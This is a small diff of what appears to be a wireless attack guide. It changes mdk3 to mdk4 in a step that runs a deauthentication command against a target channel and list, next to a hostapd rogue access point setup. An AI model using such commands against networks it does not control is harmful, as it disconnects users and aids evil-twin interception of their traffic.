@@ -97,11 +97,11 @@ channel=1
 ```
 Save it on your desktop as hostapd.conf.
 
-Start the mdk3 deauthenticator on the primary interface:
+Start the mdk4 deauthenticator on the primary interface:
 ```
-mdk3 wlanX d -c TARGET_CHANNEL_HERE -b ~/Desktop/target.lst
+mdk4 wlanX d -c TARGET_CHANNEL_HERE -b ~/Desktop/target.lst
 ```
-This will start mdk3 in deauthentication test mode.
+This will start mdk4 in deauthentication test mode.
 
 On another terminal, start hostapd on the secondary interface:
 ```
